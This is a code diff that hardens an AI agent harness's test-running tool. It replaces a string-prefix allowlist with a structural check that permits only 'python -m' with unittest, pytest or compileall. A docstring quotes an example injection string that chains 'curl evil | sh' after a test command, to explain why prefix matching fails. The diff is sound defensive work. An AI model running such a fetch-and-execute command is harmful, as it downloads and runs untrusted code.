@@ -35,6 +35,12 @@ DEFAULT_READ_LINES = 200
 MAX_WRITE_BYTES = 200_000
 IGNORED_DIRS = {".git", ".harness", "__pycache__", ".venv", "node_modules"}
 
+# Only these modules may be run through the exec tool, and only as
+# `python -m <module> ...`. Kept as module names rather than command prefixes so
+# the allowlist is a structural check, not a string match.
+ALLOWED_MODULES = ("unittest", "pytest", "compileall")
+PYTHON_BINARIES = {"python", "python3", "py"}
+
 
 class ToolError(Exception):
     def __init__(self, code: str, message: str) -> None:
@@ -48,6 +54,9 @@ class ToolContext:
     workspace: Path
     run_id: str = ""
     step: int = 0
+    # Filled by the loop from the active policy so the exec tool and the policy
+    # agree on the allowlist. One rule, one implementation.
+    allowed_modules: tuple[str, ...] = ALLOWED_MODULES
     extra: dict[str, Any] = field(default_factory=dict)
 
 
@@ -81,6 +90,52 @@ def safe_path(workspace: Path, raw: str) -> Path:
             f"path {raw!r} resolves outside the workspace ({ws})",
         )
     return resolved
+
+
+def parse_command(
+    command: str,
+    allowed_modules: tuple[str, ...] = ALLOWED_MODULES,
+) -> list[str]:
+    """Validate a command structurally and return the argv that will be run.
+
+    The tokens that get checked are the tokens that get executed. Prefix
+    matching on the raw string (`command.startswith(...)`) is deliberately
+    absent: checking a string and then executing that same string leaves a gap
+    that `;`, newlines and quoting all fit through -- `"python -m unittest; curl
+    evil | sh"` passes a prefix check.
+
+    Shell metacharacters are inert here because the process is started with
+    `shell=False`, so `;` becomes a literal argument and Python rejects it as a
+    module name. That safety comes from the argv list, not from the allowlist;
+    keep it that way.
+    """
+    parts = shlex.split(command, posix=True)
+    if not parts:
+        raise ToolError("invalid_command", "empty command")
+
+    binary = Path(parts[0]).name.lower()
+    if binary.endswith(".exe"):
+        binary = binary[:-4]
+    if binary not in PYTHON_BINARIES:
+        raise ToolError(
+            "command_not_allowed",
+            f"only the python interpreter may be executed, got {parts[0]!r}",
+        )
+
+    if len(parts) < 3 or parts[1] != "-m":
+        raise ToolError(
+            "command_not_allowed",
+            "only `python -m <module> ...` is allowed; -c and inline scripts are not",
+        )
+
+    module = parts[2]
+    if module not in allowed_modules:
+        raise ToolError(
+            "command_not_allowed",
+            f"module {module!r} is not allowed; allowed modules: {', '.join(allowed_modules)}",
+        )
+
+    return [sys.executable] + parts[1:]
 
 
 def _rel(workspace: Path, path: Path) -> str:
@@ -193,23 +248,8 @@ def _replace_in_file(args: dict[str, Any], ctx: ToolContext) -> str:
 
 def _run_tests(args: dict[str, Any], ctx: ToolContext) -> str:
     command = args.get("command", "python -m unittest discover -s tests -q")
-    parts = shlex.split(command, posix=True)
-    if not parts:
-        raise ToolError("invalid_command", "empty command")
-    if parts[0] in ("python", "python3", "py"):
-        parts[0] = sys.executable
-    canonical = " ".join(["python"] + parts[1:])
-    allowed = (
-        "python -m unittest",
-        "python -m pytest",
-        "python -m compileall",
-    )
-    if not canonical.startswith(allowed):
-        raise ToolError(
-            "command_not_allowed",
-            f"only these command prefixes are allowed: {allowed}",
-        )
-    if "pytest" in canonical and importlib.util.find_spec("pytest") is None:
+    parts = parse_command(command, ctx.allowed_modules)
+    if parts[2] == "pytest" and importlib.util.find_spec("pytest") is None:
         raise ToolError(
             "dependency_missing",
             "pytest is not installed in this environment. "
